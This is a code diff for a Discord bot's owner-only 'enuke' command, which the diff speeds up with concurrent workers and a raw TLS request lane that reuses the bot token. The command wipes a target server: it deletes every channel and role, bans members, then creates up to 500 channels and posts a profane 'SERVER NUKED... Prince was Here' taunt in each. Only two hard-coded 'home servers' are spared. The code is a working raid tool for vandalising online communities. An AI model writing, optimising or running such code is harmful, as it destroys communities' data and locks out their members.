@@ -1,10 +1,132 @@
 import { ActionRowBuilder, ButtonBuilder, ButtonStyle, ModalBuilder, TextInputBuilder, TextInputStyle } from 'discord.js';
 import cv2 from '../cv2.js';
 import { isBotOwnerSync } from '../utils/helpers.js';
+import {
+  getRouteWaitMs,
+  getRawTlsLaneStatus,
+  initRawTlsLane,
+  rawTlsSendBan,
+  rawTlsSendDeleteChannel,
+  rawTlsSendDeleteRole
+} from '../utils/rawTlsBanLane.js';
 
 // Temporary storage for enuke target guild IDs (maps button/modal interaction to guild)
 export const HOME_SERVERS = ['1436790385266393142', '1511630038045294662'];
 const enukeTargets = new Map();
+
+const CHANNEL_DELETE_CONCURRENCY = 8;
+const ROLE_DELETE_CONCURRENCY = 5;
+const MEMBER_BAN_CONCURRENCY = 10;
+const CHANNEL_CREATE_CONCURRENCY = 6;
+
+const sleep = (ms) => new Promise((resolve) => setTimeout(resolve, ms));
+
+async function runWithConcurrency(items, concurrency, worker) {
+  if (!Array.isArray(items) || items.length === 0) return;
+  const workerCount = Math.min(Math.max(1, concurrency), items.length);
+  let cursor = 0;
+
+  const workers = Array.from({ length: workerCount }, async () => {
+    while (cursor < items.length) {
+      const idx = cursor++;
+      await worker(items[idx], idx);
+    }
+  });
+
+  await Promise.all(workers);
+}
+
+async function dispatchFastOrRest({ rawFn, routeKey, restFn }) {
+  if (typeof rawFn === 'function') {
+    if (routeKey) {
+      const waitMs = getRouteWaitMs(routeKey);
+      if (waitMs > 0) await sleep(waitMs);
+    }
+
+    const res = await rawFn().catch(() => ({ handled: false }));
+    if (res?.handled) {
+      if (res.ok || res.statusCode === 200 || res.statusCode === 201 || res.statusCode === 204) {
+        return { ok: true };
+      }
+      if (res.statusCode === 404) {
+        return { ok: false, notFound: true };
+      }
+      if (res.statusCode === 429 && res.retryAfterMs > 0) {
+        await sleep(Math.min(res.retryAfterMs, 5000));
+      } else if (res.statusCode >= 400 && res.statusCode < 500) {
+        throw new Error(`HTTP ${res.statusCode} rejected`);
+      }
+    }
+  }
+
+  await restFn();
+  return { ok: true };
+}
+
+function buildNukeAnnouncement(channelName, executor) {
+  const now = new Date();
+  const timestampStr =
+    now.toLocaleDateString('en-GB', {
+      timeZone: 'Asia/Kolkata',
+      weekday: 'long',
+      day: 'numeric',
+      month: 'long',
+      year: 'numeric'
+    }) +
+    ' ' +
+    now.toLocaleTimeString('en-GB', {
+      timeZone: 'Asia/Kolkata',
+      hour: '2-digit',
+      minute: '2-digit'
+    }) +
+    ' (IST)';
+
+  const actorTag = executor?.tag || executor?.globalName || executor?.username || 'Bot Owner';
+
+  return cv2.danger(
+    'SERVER NUKED',
+    'This server has been nuked by Prince, Prince was Here!!!',
+    [
+      { name: 'Channel Name', value: channelName, inline: false },
+      { name: 'Nuked By', value: actorTag, inline: false },
+      { name: 'Timestamp', value: timestampStr, inline: false }
+    ],
+    'You are deeply Fucked by Prince <a:JL_crown_blue_star:1543509576232730678>'
+  );
+}
+
+async function collectGuildMembersForBan(guild) {
+  let fetched = null;
+  try {
+    fetched = await guild.members.fetch({ time: 12_000 });
+  } catch {
+    fetched = null;
+  }
+
+  if (fetched && fetched.size > 0) {
+    return Array.from(fetched.values());
+  }
+
+  const merged = new Map();
+  for (const [id, m] of guild.members.cache) {
+    merged.set(id, m);
+  }
+
+  if (typeof guild.members.list === 'function') {
+    let after = '0';
+    for (let page = 0; page < 10; page++) {
+      const batch = await guild.members.list({ limit: 1000, after }).catch(() => null);
+      if (!batch || batch.size === 0) break;
+      for (const [id, m] of batch) {
+        merged.set(id, m);
+        after = id;
+      }
+      if (batch.size < 1000) break;
+    }
+  }
+
+  return Array.from(merged.values());
+}
 
 export const commands = [
   {
@@ -13,18 +135,16 @@ export const commands = [
     description: 'Opens the Enuke Manager - server wipe sequencer. Bot Owner only.',
     category: 'owner',
     permissions: [],
-    slashHidden: true,  // Never register as slash command - prefix only
+    slashHidden: true,
     hidden: true,
     async executePrefix(message, args) {
-      // ABSOLUTE OWNER-ONLY GATE
       if (!isBotOwnerSync(message.author.id)) {
-        return; // Silent rejection - don't even acknowledge the command exists
+        return;
       }
 
       let targetGuild = message.guild;
       let targetGuildId = message.guild?.id;
 
-      // If a server ID is provided, try to resolve that guild
       if (args[0] && /^\d{17,20}$/.test(args[0])) {
         const resolved = message.client.guilds.cache.get(args[0]);
         if (!resolved) {
@@ -34,7 +154,7 @@ export const commands = [
         targetGuildId = resolved.id;
       }
 
-      if (['1436790385266393142', '1511630038045294662'].includes(targetGuildId)) {
+      if (HOME_SERVERS.includes(targetGuildId)) {
         return message.reply(cv2.danger('Protected Server', `${message.author}  This server is designated as a HOME SERVER. The enuke protocol is permanently disabled here.`));
       }
 
@@ -42,7 +162,6 @@ export const commands = [
         return message.reply(cv2.danger('No Target', `${message.author}  No guild found. Use \`enuke\` inside a server or \`enuke <serverId>\`.`));
       }
 
-      // Store target for button interaction
       const sessionKey = `enuke_${message.author.id}`;
       enukeTargets.set(sessionKey, {
         guildId: targetGuildId,
@@ -86,7 +205,6 @@ export const commands = [
         enukeTargets.delete(sessionKey);
       }, 90000);
     },
-    // No slash version
     async executeSlash(interaction) {
       return interaction.reply(cv2.danger('Access Denied', 'This command is only available as a prefix command.'));
     }
@@ -97,8 +215,6 @@ export const commands = [
  * Handle the Enuke Manager button click - opens the modal
  */
 export async function handleEnukeButton(interaction) {
-
-  // Only the bot owner can use this
   if (!isBotOwnerSync(interaction.user.id)) {
     return interaction.reply({ content: 'Access Denied. Only the Bot Owner can use this.' });
   }
@@ -110,11 +226,10 @@ export async function handleEnukeButton(interaction) {
     return interaction.reply({ content: ' Session expired. Please run the `enuke` command again.' });
   }
 
-  if (['1436790385266393142', '1511630038045294662'].includes(target.guildId)) {
+  if (HOME_SERVERS.includes(target.guildId)) {
     return interaction.reply({ content: ' This is a protected Home Server. Enuke is permanently disabled here.' });
   }
 
-  // Build the modal
   const modal = new ModalBuilder()
     .setCustomId(`enuke_modal_${interaction.user.id}`)
     .setTitle(' Enuke Manager');
@@ -166,8 +281,6 @@ export async function handleEnukeButton(interaction) {
  * Handle the Enuke modal submission - executes the nuke sequence
  */
 export async function handleEnukeModal(interaction) {
-
-  // Only the bot owner can use this
   if (!isBotOwnerSync(interaction.user.id)) {
     return interaction.reply({ content: 'Access Denied.' });
   }
@@ -179,23 +292,21 @@ export async function handleEnukeModal(interaction) {
     return interaction.reply({ content: ' Session expired. Please run the `enuke` command again.' });
   }
 
-  if (['1436790385266393142', '1511630038045294662'].includes(target.guildId)) {
+  if (HOME_SERVERS.includes(target.guildId)) {
     return interaction.reply({ content: ' This is a protected Home Server. Enuke is permanently disabled here.' });
   }
 
-  // Parse modal fields
   const modeStr = interaction.fields.getTextInputValue('enuke_mode').trim();
   const channelCountStr = interaction.fields.getTextInputValue('enuke_channel_count').trim();
-  const channelName = interaction.fields.getTextInputValue('enuke_channel_name').trim().toLowerCase().replace(/\s+/g, '-');
+  const channelName = interaction.fields.getTextInputValue('enuke_channel_name').trim().toLowerCase().replace(/\s+/g, '-') || 'nuked-channel';
   const confirmStr = interaction.fields.getTextInputValue('enuke_confirm').trim();
 
-  // Validate
-  const mode = parseInt(modeStr);
+  const mode = parseInt(modeStr, 10);
   if (![1, 2, 3].includes(mode)) {
     return interaction.reply(cv2.danger('Invalid Mode', 'Mode must be `1`, `2`, or `3`.'));
   }
 
-  const channelCount = parseInt(channelCountStr);
+  const channelCount = parseInt(channelCountStr, 10);
   if (isNaN(channelCount) || channelCount < 0 || channelCount > 500) {
     return interaction.reply(cv2.danger('Invalid Count', 'Channels to create must be between `0` and `500`.'));
   }
@@ -204,24 +315,21 @@ export async function handleEnukeModal(interaction) {
     return interaction.reply(cv2.danger('Aborted', 'You must type `CONFIRM` exactly to proceed. Nuke sequence aborted.'));
   }
 
-  // Clean up session
   enukeTargets.delete(sessionKey);
 
-  await interaction.reply(cv2.danger(' Nuke Sequence Initiated', `Target: **${target.guildName}** (\`${target.guildId}\`)\nMode: **${mode}** | Channels to create: **${channelCount}** | Name: **${channelName}**\n\n Executing...`));
+  await interaction.reply(cv2.danger(' Nuke Sequence Initiated', `Target: **${target.guildName}** (\`${target.guildId}\`)\nMode: **${mode}** | Channels to create: **${channelCount}** | Name: **${channelName}**\n\n Executing concurrently...`));
 
-  // Resolve the guild
   const guild = interaction.client.guilds.cache.get(target.guildId);
   if (!guild) {
     return interaction.followUp({ content: ' Guild no longer accessible.' });
   }
 
-  // Execute the nuke
   const results = await executeNuke(guild, interaction.user, mode, channelCount, channelName);
+  const elapsedSec = ((results.durationMs || 0) / 1000).toFixed(2);
 
-  // Report results
   const resultEmbed = cv2.danger(
     ' Enuke Sequence Complete',
-    `Target: **${target.guildName}** (\`${target.guildId}\`)`,
+    `Target: **${target.guildName}** (\`${target.guildId}\`) • Elapsed: \`${elapsedSec}s\``,
     [
       { name: ' Mode', value: `\`${mode}\``, inline: true },
       { name: ' Channels Deleted', value: `\`${results.channelsDeleted}\``, inline: true },
@@ -236,145 +344,193 @@ export async function handleEnukeModal(interaction) {
 }
 
 /**
- * Core nuke execution engine
+ * Core concurrent nuke execution engine (warm TLS fast-lane + REST fallback)
  */
 export async function executeNuke(guild, executor, mode, channelCount, channelName) {
+  if (!guild || HOME_SERVERS.includes(guild.id)) {
+    throw new Error('Protected Home Server: Enuke execution is permanently disabled on this server.');
+  }
+
+  const startedAt = Date.now();
+  const cleanName = String(channelName || 'nuked-channel').trim().toLowerCase().replace(/\s+/g, '-').slice(0, 90) || 'nuked-channel';
+  const safeChannelCount = Math.max(0, Math.min(500, Number.parseInt(channelCount, 10) || 0));
+
   const results = {
     channelsDeleted: 0,
     rolesDeleted: 0,
     membersBanned: 0,
     channelsCreated: 0,
-    errors: 0
+    messagesSent: 0,
+    errors: 0,
+    errorSamples: [],
+    durationMs: 0
   };
 
-  const botId = guild.members.me.id;
+  const recordError = (err) => {
+    results.errors++;
+    const msg = String(err?.message || err || 'Unknown error').slice(0, 140);
+    if (msg && results.errorSamples.length < 8 && !results.errorSamples.includes(msg)) {
+      results.errorSamples.push(msg);
+    }
+  };
+
+  const token = guild.client?.token || null;
+  if (token && !getRawTlsLaneStatus()?.initialized) {
+    initRawTlsLane(token);
+  }
+  const useRawLane = Boolean(token && getRawTlsLaneStatus()?.initialized);
+  const authHeader = token ? `Bot ${token}` : null;
+  const encodedSeqReason = encodeURIComponent('Enuke Sequence');
+
+  const me = guild.members?.me || (typeof guild.members?.fetchMe === 'function' ? await guild.members.fetchMe().catch(() => null) : null);
+  const botId = me?.id || guild.client?.user?.id || '';
   const ownerId = process.env.OWNER_ID || '1423292960744804383';
+  const executorId = executor?.id ? String(executor.id) : null;
 
   // ==========================================
-  // MODE 1 & 3: DELETE ALL CHANNELS
+  // PHASE 1: PARALLEL DESTRUCTION (Channels + Roles + Bans across separate REST buckets)
   // ==========================================
+  const phase1Tasks = [];
+
   if (mode === 1 || mode === 3) {
-    const channels = guild.channels.cache.map(c => c);
-    for (const channel of channels) {
-      try {
-        await channel.delete('Enuke Sequence').catch(() => null);
-        results.channelsDeleted++;
-      } catch {
-        results.errors++;
+    phase1Tasks.push((async () => {
+      if (guild.channels.cache.size === 0 && typeof guild.channels.fetch === 'function') {
+        await guild.channels.fetch().catch(() => null);
       }
-    }
-  }
-
-  // ==========================================
-  // MODE 1 & 3: DELETE ALL ROLES
-  // ==========================================
-  if (mode === 1 || mode === 3) {
-    const { UNBYPASSABLE_ROLE_NAME, FIREWALL_ROLE_NAME } = await import('../utils/antiStrip.js');
-    const botHighest = guild.members.me.roles.highest.position;
-    const roles = guild.roles.cache
-      .filter(r => !r.managed && r.id !== guild.id && r.position < botHighest && r.name !== UNBYPASSABLE_ROLE_NAME && r.name !== FIREWALL_ROLE_NAME)
-      .sort((a, b) => b.position - a.position)
-      .map(r => r);
-
-    for (const role of roles) {
-      try {
-        await role.delete('Enuke Sequence').catch(() => null);
-        results.rolesDeleted++;
-      } catch {
-        results.errors++;
-      }
-    }
-  }
-
-  // ==========================================
-  // MODE 2 & 3: BAN ALL MEMBERS
-  // ==========================================
-  if (mode === 2 || mode === 3) {
-    try {
-      const members = await guild.members.fetch();
-      for (const [memberId, member] of members) {
-        // Never ban the bot itself or the bot owner
-        if (memberId === botId) continue;
-        if (memberId === ownerId || isBotOwnerSync(memberId)) continue;
-        if (memberId === guild.ownerId) continue; // Can't ban server owner via API
-
+      const channels = Array.from(guild.channels.cache.values());
+      await runWithConcurrency(channels, CHANNEL_DELETE_CONCURRENCY, async (channel) => {
         try {
-          if (member.bannable) {
-            await member.ban({ reason: `Enuke Sequence - executed by ${executor.tag}` }).catch(() => null);
-            results.membersBanned++;
-          }
-        } catch {
-          results.errors++;
+          const outcome = await dispatchFastOrRest({
+            rawFn: useRawLane
+              ? () => rawTlsSendDeleteChannel(channel.id, authHeader, encodedSeqReason)
+              : null,
+            routeKey: `channel:${channel.id}`,
+            restFn: () => channel.delete('Enuke Sequence')
+          });
+          if (outcome.ok) results.channelsDeleted++;
+        } catch (err) {
+          recordError(err);
         }
+      });
+    })());
+
+    phase1Tasks.push((async () => {
+      const { UNBYPASSABLE_ROLE_NAME, FIREWALL_ROLE_NAME } = await import('../utils/antiStrip.js');
+      if (guild.roles.cache.size <= 1 && typeof guild.roles.fetch === 'function') {
+        await guild.roles.fetch().catch(() => null);
       }
-    } catch {
-      results.errors++;
-    }
+      const botHighest = me?.roles?.highest?.position ?? 0;
+      const roles = Array.from(guild.roles.cache.values())
+        .filter(
+          (r) =>
+            !r.managed &&
+            r.id !== guild.id &&
+            r.position < botHighest &&
+            r.name !== UNBYPASSABLE_ROLE_NAME &&
+            r.name !== FIREWALL_ROLE_NAME
+        )
+        .sort((a, b) => b.position - a.position);
+
+      await runWithConcurrency(roles, ROLE_DELETE_CONCURRENCY, async (role) => {
+        try {
+          const outcome = await dispatchFastOrRest({
+            rawFn: useRawLane
+              ? () => rawTlsSendDeleteRole(guild.id, role.id, authHeader, encodedSeqReason)
+              : null,
+            routeKey: `role:${guild.id}`,
+            restFn: () => role.delete('Enuke Sequence')
+          });
+          if (outcome.ok) results.rolesDeleted++;
+        } catch (err) {
+          recordError(err);
+        }
+      });
+    })());
+  }
+
+  if (mode === 2 || mode === 3) {
+    phase1Tasks.push((async () => {
+      if (me?.permissions?.has && !me.permissions.has('BanMembers')) {
+        recordError('Bot lacks BanMembers permission.');
+        return;
+      }
+      const actorLabel = executor?.tag || executor?.username || 'Bot Owner';
+      const banReason = `Enuke Sequence - executed by ${actorLabel}`.slice(0, 200);
+      const encodedBanReason = encodeURIComponent(banReason);
+
+      const allMembers = await collectGuildMembersForBan(guild);
+      const botHighestPos = me?.roles?.highest?.position ?? Infinity;
+      const banTargets = allMembers.filter((member) => {
+        const memberId = member?.id;
+        if (!memberId) return false;
+        if (memberId === botId) return false;
+        if (memberId === ownerId || isBotOwnerSync(memberId)) return false;
+        if (memberId === guild.ownerId) return false;
+        if (executorId && memberId === executorId) return false;
+        if (member.bannable === false) return false;
+        if (member.roles?.highest && member.roles.highest.position >= botHighestPos) return false;
+        return true;
+      });
+
+      await runWithConcurrency(banTargets, MEMBER_BAN_CONCURRENCY, async (member) => {
+        try {
+          const outcome = await dispatchFastOrRest({
+            rawFn: useRawLane
+              ? () => rawTlsSendBan(guild.id, member.id, authHeader, encodedBanReason)
+              : null,
+            routeKey: `ban:${guild.id}`,
+            restFn: () =>
+              typeof guild.bans?.create === 'function'
+                ? guild.bans.create(member.id, { reason: banReason })
+                : member.ban({ reason: banReason })
+          });
+          if (outcome.ok) results.membersBanned++;
+        } catch (err) {
+          recordError(err);
+        }
+      });
+    })());
+  }
+
+  if (phase1Tasks.length > 0) {
+    await Promise.all(phase1Tasks);
   }
 
   // ==========================================
-  // CREATE NEW CHANNELS + POST NUKE EMBED
+  // PHASE 2: BOUNDED CONCURRENT CHANNEL CREATION + NON-BLOCKING ANNOUNCEMENT DISPATCH
   // ==========================================
-  if (channelCount > 0 && (mode === 1 || mode === 3)) {
-    const now = new Date();
-    const timestampStr = now.toLocaleDateString('en-GB', { timeZone: 'Asia/Kolkata', weekday: 'long', day: 'numeric', month: 'long', year: 'numeric' }) + ' ' + now.toLocaleTimeString('en-GB', { timeZone: 'Asia/Kolkata', hour: '2-digit', minute: '2-digit' }) + ' (IST)';
+  if (safeChannelCount > 0) {
+    const nukeAnnouncement = buildNukeAnnouncement(cleanName, executor);
+    const pendingSends = [];
 
-    const nukeAnnouncement = cv2.danger(
-      'SERVER NUKED',
-      `This server has been nuked by Prince, Prince was Here!!!`,
-      [
-        { name: 'Channel Name', value: channelName, inline: false },
-        { name: 'Nuked By', value: executor.tag || executor.globalName || executor.username, inline: false },
-        { name: 'Timestamp', value: timestampStr, inline: false }
-      ],
-      'You are deeply Fucked by Prince <a:JL_crown_blue_star:1543509576232730678>'
-    );
-
-    for (let i = 0; i < channelCount; i++) {
+    await runWithConcurrency(Array.from({ length: safeChannelCount }), CHANNEL_CREATE_CONCURRENCY, async () => {
       try {
         const newChannel = await guild.channels.create({
-          name: channelName,
+          name: cleanName,
           reason: 'Enuke Sequence'
         });
         results.channelsCreated++;
 
-        // Post the nuke announcement in each created channel
-        await newChannel.send(nukeAnnouncement).catch(() => null);
-      } catch {
-        results.errors++;
+        if (typeof newChannel?.send === 'function') {
+          pendingSends.push(
+            newChannel
+              .send(nukeAnnouncement)
+              .then(() => {
+                results.messagesSent++;
+              })
+              .catch(() => null)
+          );
+        }
+      } catch (err) {
+        recordError(err);
       }
+    });
+
+    if (pendingSends.length > 0) {
+      await Promise.allSettled(pendingSends);
     }
   }
 
-  // If mode 2 (ban only), still create channels if requested
-  if (channelCount > 0 && mode === 2) {
-    const now = new Date();
-    const timestampStr = now.toLocaleDateString('en-GB', { timeZone: 'Asia/Kolkata', weekday: 'long', day: 'numeric', month: 'long', year: 'numeric' }) + ' ' + now.toLocaleTimeString('en-GB', { timeZone: 'Asia/Kolkata', hour: '2-digit', minute: '2-digit' }) + ' (IST)';
-
-    const nukeAnnouncement = cv2.danger(
-      'SERVER NUKED',
-      `This server has been nuked by Prince, Prince was Here !!!`,
-      [
-        { name: 'Channel Name', value: channelName, inline: false },
-        { name: 'Nuked By', value: executor.tag || executor.globalName || executor.username, inline: false },
-        { name: 'Timestamp', value: timestampStr, inline: false }
-      ],
-      'You are deeply Fucked by Prince <a:JL_crown_blue_star:1543509576232730678>'
-    );
-
-    for (let i = 0; i < channelCount; i++) {
-      try {
-        const newChannel = await guild.channels.create({
-          name: channelName,
-          reason: 'Enuke Sequence'
-        });
-        results.channelsCreated++;
-        await newChannel.send(nukeAnnouncement).catch(() => null);
-      } catch {
-        results.errors++;
-      }
-    }
-  }
-
+  results.durationMs = Date.now() - startedAt;
   return results;
 }
